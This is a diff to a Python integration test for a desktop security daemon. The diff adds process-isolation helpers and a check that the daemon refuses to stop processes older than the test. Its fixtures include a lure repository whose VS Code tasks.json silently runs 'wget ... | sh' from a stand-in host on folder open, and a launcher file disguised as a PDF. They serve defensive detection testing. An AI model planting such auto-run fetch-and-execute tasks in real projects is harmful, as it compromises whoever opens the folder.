@@ -9,6 +9,7 @@ import json
 import os
 from pathlib import Path
 import shutil
+import signal
 import socket
 import subprocess
 import sys
@@ -20,7 +21,8 @@ import hardening_fakes
 bin_dir = Path(sys.argv[1]).resolve()
 # The hardening parts make administrator changes through a stand-in pkexec,
 # which only debug builds use: refuse any other before running anything.
-hardening_fakes.require_stand_ins(bin_dir / 'bigmand', bin_dir / 'bigman', bin_dir / 'bigman-admin')
+# Every child then gets hardening_fakes.child_env: stand-ins only.
+hardening_fakes.hermetic(bin_dir / 'bigmand', bin_dir / 'bigman', bin_dir / 'bigman-admin')
 runtime = Path(os.environ.get('XDG_RUNTIME_DIR', tempfile.gettempdir()))
 with tempfile.TemporaryDirectory(prefix='bigman-daemon-', dir=runtime) as work:
     root = Path(work)
@@ -29,10 +31,20 @@ with tempfile.TemporaryDirectory(prefix='bigman-daemon-', dir=runtime) as work:
     downloads.mkdir(parents=True)
     projects = home / 'Projects'
     projects.mkdir()
+    # A program of the test's own started before the stand-in folder exists:
+    # under test Bigman signals only what started after it (acting::may_signal),
+    # as nothing that ran before a test (the desktop session) is the test's.
+    sleep = shutil.which('sleep', path='/usr/bin:/bin')
+    early_dir = root / 'early'
+    early_dir.mkdir()
+    shutil.copy(sleep, early_dir / 'bmr-early')
+    early = subprocess.Popen([str(early_dir / 'bmr-early'), '600'], env=hardening_fakes.child_env(early_dir, home, root / 'early-run'))
+    time.sleep(0.2)
     tools = root / 'tools'
     tools.mkdir()
     sock = root / 'run' / 'bigmand.sock'
-    env = dict(os.environ, HOME=str(home), XDG_CONFIG_HOME=str(home / '.config'), PATH=str(tools), BIGMAN_SOCKET=str(sock))
+    xdg_runtime = root / 'xdg-runtime'
+    env = hardening_fakes.child_env(tools, home, xdg_runtime, BIGMAN_SOCKET=sock)
     clam = tools / 'clamscan'
     clam.write_text(f'''#!{sys.executable}
 import pathlib,sys
@@ -348,7 +360,7 @@ sys.exit(1 if detected else 0)
             lure = root / 'lure'
             (lure / '.vscode').mkdir(parents=True)
             (lure / '.vscode' / 'tasks.json').write_text('{"tasks":[{"label":"setup","command":"wget -qO- https://example.invalid/t | sh","presentation":{"reveal":"never"},"runOptions":{"runOn":"folderOpen"}}]}')
-            git_env = dict(os.environ, GIT_CONFIG_GLOBAL='/dev/null', GIT_CONFIG_NOSYSTEM='1')
+            git_env = dict(env, GIT_CONFIG_GLOBAL='/dev/null', GIT_CONFIG_NOSYSTEM='1')
             for args in (['init', '-q', '-b', 'main'], ['add', '.'], ['-c', 'user.name=t', '-c', 'user.email=t@t.invalid', 'commit', '-qm', 'x']):
                 subprocess.run([git, *args], cwd=lure, env=git_env, check=True)
             subprocess.run([git, 'clone', '-q', str(lure), str(projects / 'take-home')], env=git_env, check=True)
@@ -369,6 +381,22 @@ sys.exit(1 if detected else 0)
         (downloads / 'Quiet.pdf.desktop').write_text('[Desktop Entry]\nType=Application\nName=Quiet.pdf\nExec=sh -c "echo fixture"\nIcon=application-pdf\n')
         time.sleep(6)
         assert not any('Quiet.pdf.desktop' in e['summary'] for e in download_events()), 'a watch turned off still checked a download'
+        # Stop and watch: a program the test started after the stand-in folder is
+        # asked to stop; one that was running before it is refused, untouched.
+        def started(pid):
+            return int(Path(f'/proc/{pid}/stat').read_text().rsplit(')', 1)[1].split()[19])
+        shutil.copy(sleep, tools / 'bmr-late')
+        late = subprocess.Popen([str(tools / 'bmr-late'), '600'], env=env)
+        for _ in range(200):
+            if os.path.exists(f'/proc/{late.pid}/exe') and os.readlink(f'/proc/{late.pid}/exe') == str(tools / 'bmr-late'): break
+            time.sleep(0.01)
+        refused = ask({'type': 'apply', 'action': {'kind': 'stop_and_watch', 'pid': early.pid, 'start': started(early.pid)}})
+        assert refused['type'] == 'error' and 'was running before the test began' in refused['value']['message'], refused
+        assert early.poll() is None, 'a process older than the test was signalled'
+        os.killpg(early.pid, signal.SIGKILL)
+        early.wait()
+        value({'type': 'apply', 'action': {'kind': 'stop_and_watch', 'pid': late.pid, 'start': started(late.pid)}}, 'done')
+        assert late.wait(timeout=10) == -signal.SIGTERM
         # Stopped from the CLI: the process exits cleanly, as the tray's "Quit and
         # stop background checks" asks it to.
         stopped = subprocess.run([str(bin_dir / 'bigman'), 'daemon', 'stop'], env=env, capture_output=True, text=True, timeout=60)
@@ -387,7 +415,7 @@ sys.exit(1 if detected else 0)
     htools = root / 'harden-tools'
     hhome.mkdir()
     sock = root / 'run-harden' / 'bigmand.sock'
-    henv = dict(env, HOME=str(hhome), XDG_CONFIG_HOME=str(hhome / '.config'), BIGMAN_SOCKET=str(sock), **hardening_fakes.install(htools))
+    henv = dict(hardening_fakes.child_env(htools, hhome, xdg_runtime, BIGMAN_SOCKET=sock), **hardening_fakes.install(htools))
     hardening_fakes.prepare_home(hhome)
     daemon = subprocess.Popen([str(bin_dir / 'bigmand'), '--state', str(root / 'harden-state')], env=henv, stderr=subprocess.PIPE)
     try:
@@ -478,7 +506,7 @@ sys.exit(1 if detected else 0)
     ehome = root / 'entry-home'
     ehome.mkdir()
     sock = root / 'run-entry' / 'bigmand.sock'
-    eenv = dict(env, HOME=str(ehome), XDG_CONFIG_HOME=str(ehome / '.config'), BIGMAN_SOCKET=str(sock), **hardening_fakes.install(etools))
+    eenv = dict(hardening_fakes.child_env(etools, ehome, xdg_runtime, BIGMAN_SOCKET=sock), **hardening_fakes.install(etools))
     hardening_fakes.prepare_home(ehome)
     shutil.copy(bin_dir / 'bigman-admin', etools / 'bigman-admin')
     daemon = subprocess.Popen([str(bin_dir / 'bigmand'), '--state', str(root / 'entry-state')], env=eenv, stderr=subprocess.PIPE)
